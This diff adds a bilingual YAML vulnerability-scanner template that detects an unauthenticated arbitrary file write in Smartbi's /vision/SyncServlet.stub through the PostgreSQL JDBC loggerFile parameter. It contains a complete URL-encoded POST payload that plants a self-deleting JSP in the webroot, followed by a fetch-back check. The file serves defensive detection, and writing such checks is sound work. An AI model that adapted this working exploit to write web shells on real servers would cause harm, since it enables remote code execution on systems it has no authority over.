@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-smartbi-loggerfile-upload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /vision/SyncServlet.stub
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: 'className=DataSourceService&methodName=testConnectionList&params=%5B%5B%7B%22password%22%3A%22%22%2C%22maxConnection%22%3A100%2C%22user%22%3A%22%22%2C%22driverType%22%3A%22POSTGRESQL%22%2C%22validationQuery%22%3A%22SELECT+1%22%2C%22url%22%3A%22jdbc%3Apostgresql%3A%2F%2Flocalhost%3A5432%2Ftest%3FApplicationName%3Dxxxuser%3Dtest%26password%3Dtest%26loggerLevel%3DDEBUG%26loggerFile%3D..%2Fwebapps%2Fsmartbi%2Fvision%2Fd76fFE.jsp%26%3C%25+out.println%281020%2A328%29%3Bnew+java.io.File%28application.getRealPath%28request.getServletPath%28%29%29%29.delete%28%29%3B+%25%3E%22%2C%22name%22%3A%22test%22%2C%22driver%22%3A%22org.postgresql.Driver%22%2C%22id%22%3A%22%22%2C%22desc%22%3A%22%22%2C%22alias%22%3A%22%22%2C%22dbCharset%22%3A%22%22%2C%22identifierQuoteString%22%3A%22%5C%22%22%2C%22transactionIsolation%22%3A-1%2C%22validationQueryMethod%22%3A0%2C%22dbToCharset%22%3A%22%22%2C%22authenticationType%22%3A%22STATIC%22%2C%22driverCatalog%22%3Anull%2C%22extendProp%22%3A%22%7B%5C%22maxWaitConnectionTime%5C%22%3A-1%2C%5C%22allowExcelImport%5C%22%3Afalse%2C%5C%22applyToSmartbixDataset%5C%22%3Afalse%2C%5C%22catalogType%5C%22%3A%5C%22ProductBuiltIn%5C%22%7D%22%7D%5D%5D'
+    AdditionalParams: ''
+    Remark: PostgreSQL JDBC loggerFile 参数把只回显 1020*328 的自删除 JSP 写到 /vision/ 下
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /vision/d76fFE.jsp
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取写入文件，验证 335760 回显（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: '335760'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: Smartbi
+Lang:
+  - java
+Tags:
+  - upload
+  - rce
+  - jdbc
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Smartbi SyncServlet PG loggerFile 任意文件写入（取回验证）
+    Description: |
+      Smartbi 的 /vision/SyncServlet.stub 未鉴权即可调用 DataSourceService.testConnectionList，
+      其中 PostgreSQL JDBC 连接串的 loggerFile 参数可指定任意服务端路径，
+      JDBC 驱动把连接日志（内容完全受 URL 控制）写进去，从而在 /vision/ 下写入可解析的 JSP。
+      判定依据（**两步取回验证**）：写入的 JSP 只输出 1020*328=335760 并自删除；
+      第 2 步 GET /vision/d76fFE.jsp，响应包含 335760 才判定漏洞（要求目标本机 5432 端口
+      有 PostgreSQL 在监听且连接成功——写日志发生在连接建立后）。
+      已知边界：需要目标本机 PostgreSQL 可连（Smartbi 标准部署自带）；JSP 执行一次即自删除，
+      不留可利用文件。
+    Solution: |
+      对 SyncServlet.stub 增加鉴权；禁止 JDBC 连接串携带 loggerFile/loggerLevel 等危险参数；
+      及时升级 Smartbi。
+  en:
+    Name: Smartbi SyncServlet PG loggerFile Arbitrary File Write (Fetch-back Verify)
+    Description: |
+      Smartbi /vision/SyncServlet.stub allows unauthenticated calls to
+      DataSourceService.testConnectionList; the loggerFile parameter of the PostgreSQL JDBC
+      URL points to an arbitrary server path, and the JDBC driver writes connection logs
+      (fully attacker-controlled via the URL) there, dropping a parseable JSP under
+      /vision/.
+      Detection (two-step fetch-back): the written JSP prints 1020*328=335760 and deletes
+      itself; step 2 GETs /vision/d76fFE.jsp — a hit requires 335760 in the response
+      (the target must have PostgreSQL listening on local 5432 so the connection and
+      logging succeed).
+      Known limits: requires a connectable local PostgreSQL (standard Smartbi deployments
+      ship one); the JSP self-deletes after one execution, leaving no exploitable file.
+    Solution: |
+      Add auth to SyncServlet.stub; strip loggerFile/loggerLevel from JDBC URLs; upgrade Smartbi.
